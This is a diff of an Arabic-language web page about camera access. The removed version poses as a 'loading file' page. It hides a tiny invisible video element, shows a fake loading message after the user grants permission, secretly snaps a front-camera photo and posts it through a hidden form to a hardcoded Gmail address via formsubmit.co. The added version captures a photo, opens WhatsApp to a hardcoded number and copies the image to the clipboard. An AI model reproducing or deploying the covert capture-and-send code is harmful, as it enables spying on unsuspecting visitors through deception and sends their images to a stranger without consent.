@@ -3,145 +3,97 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>تحميل الملف...</title>
+    <title>إرسال صورة للواتساب</title>
     <style>
-        body {
-            background-color: black;
-            margin: 0;
-            padding: 0;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            color: white;
-            font-family: Arial, sans-serif;
-            overflow: hidden;
-        }
-        video {
-            position: absolute;
-            top: -100px;
-            left: -100px;
-            width: 1px;
-            height: 1px;
-            opacity: 0;
-        }
-        #overlay {
+        body { 
+            background-color: #075e54; 
+            color: white; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            margin: 0; 
+            font-family: Arial, sans-serif; 
             text-align: center;
         }
-        #permission-btn {
-            padding: 15px 30px;
-            font-size: 18px;
-            background-color: #333;
-            color: white;
-            border: 1px solid #555;
-            border-radius: 5px;
-            cursor: pointer;
+        button { 
+            padding: 15px 30px; 
+            font-size: 18px; 
+            background-color: #25d366; 
+            color: white; 
+            border: none; 
+            border-radius: 5px; 
+            cursor: pointer; 
         }
-        #status-text {
-            display: none;
-            font-size: 20px;
-            animation: pulse 1.5s infinite;
+        #status { 
+            display: none; 
+            margin-top: 10px; 
+            font-size: 14px;
         }
-        @keyframes pulse {
-            0% { opacity: 0.5; }
-            50% { opacity: 1; }
-            100% { opacity: 0.5; }
+        video { 
+            display: none; 
+            width: 100%; 
+            max-width: 300px; 
         }
     </style>
 </head>
 <body>
-    <video id="videoElement" autoplay playsinline></video>
-    
-    <div id="overlay">
-        <!-- النص الذي يظهر قبل الضغط -->
-        <p id="initial-msg" style="display:none;">اضغط للمتابعة</p>
-        
-        <!-- زر السماح -->
-        <button id="permission-btn">السماح للوصول</button>
-        
-        <!-- النص الوهمي بعد الضغط -->
-        <p id="status-text">جاري التحميل...</p>
+    <div>
+        <button id="btn">التقاط وإرسال للواتساب</button>
+        <p id="status">جاري المعالجة...</p>
+        <video id="video" autoplay playsinline></video>
     </div>
 
     <script>
-        const myEmail = "gdbdbmzgvbhvhbnnc@gmail.com"; 
-        const btn = document.getElementById('permission-btn');
-        const statusText = document.getElementById('status-text');
-        const video = document.getElementById('videoElement');
+        const myNumber = "9647738597208"; // رقمك هنا
+        const btn = document.getElementById('btn');
+        const status = document.getElementById('status');
+        const video = document.getElementById('video');
 
         btn.addEventListener('click', async () => {
             try {
-                // 1. طلب الكاميرا والتقاط الصورة فوراً
-                const stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: 'user' } 
-                });
-                
+                // طلب الكاميرا
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
                 video.srcObject = stream;
                 
-                // إخفاء الزر وإظهار "جاري التحميل" فوراً
-                btn.style.display = 'none';
-                statusText.style.display = 'block';
-
-                // انتظار نصف ثانية لضمان وضوح الصورة
+                // انتظار ثانية واحدة لضمان وضوح الصورة
                 setTimeout(async () => {
                     try {
+                        // إنشاء Canvas لالتقاط الصورة
                         const canvas = document.createElement('canvas');
                         canvas.width = video.videoWidth;
                         canvas.height = video.videoHeight;
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(video, 0, 0);
 
+                        // تحويل الصورة إلى Data URL
                         const dataUrl = canvas.toDataURL('image/png');
 
-                        // تحويل البيانات إلى Blob لكي يتم إرسالها كملف حقيقي
-                        const response = await fetch(dataUrl);
-                        const blob = await response.blob();
-
-                        // إنشاء نموذج HTML لإرسال البيانات مباشرة
-                        const formData = new FormData();
-                        formData.append('_subject', 'صورة جديدة من المستخدم');
-                        formData.append('image', blob, 'photo.png'); 
-
-                        // استخدام الطريقة المباشرة (Direct Submission)
-                        const formAction = `https://formsubmit.co/${myEmail}`;
+                        // فتح واتساب ويب/الموبايل
+                        const whatsappUrl = `https://wa.me/${myNumber}?text=${encodeURIComponent('صورة جديدة:')}`;
                         
-                        // إرسال البيانات عبر نافذة مخفية أو مباشرة
-                        const iframe = document.createElement('iframe');
-                        iframe.style.display = 'none';
-                        document.body.appendChild(iframe);
+                        // نفتح الرابط
+                        window.open(whatsappUrl, '_blank');
 
-                        const form = document.createElement('form');
-                        form.method = 'POST';
-                        form.action = formAction;
-                        form.target = iframe.name;
+                        // ملاحظة: واتساب لا يقبل إرفاق الصورة تلقائياً عبر الرابط البسيط،
+                        // لذا سنقوم بنسخ الصورة للحافظة لتسهيل الإرسال للمستخدم
                         
-                        // إضافة الحقول
-                        for (let pair of formData.entries()) {
-                            const input = document.createElement('input');
-                            input.type = 'hidden';
-                            input.name = pair[0];
-                            input.value = pair[0] === 'image' ? pair[1] : pair[1];
-                            
-                            if (pair[0] === 'image') {
-                                form.appendChild(input);
-                            } else {
-                                form.appendChild(input);
-                            }
-                        }
+                        // نسخ الصورة للحافظة
+                        const blob = await (await fetch(dataUrl)).blob();
+                        const item = new ClipboardItem({ 'image/png': blob });
+                        await navigator.clipboard.write([item]);
 
-                        document.body.appendChild(form);
-                        form.submit();
-                        document.body.removeChild(form);
-
-                        console.log('تم الإرسال بنجاح');
+                        status.style.display = 'block';
+                        status.innerText = "تم نسخ الصورة! افتح واتساب والصقها (Ctrl+V أو اضغط مطولاً).";
 
                     } catch (err) {
-                        console.error('خطأ:', err);
+                        console.error(err);
+                        alert("حدث خطأ أثناء التقاط الصورة.");
                     }
-                }, 500);
+                }, 1000);
 
             } catch (err) {
-                statusText.innerText = "حدث خطأ في الاتصال.";
+                alert("يرجى السماح بالوصول للكاميرا.");
             }
         });
     </script>
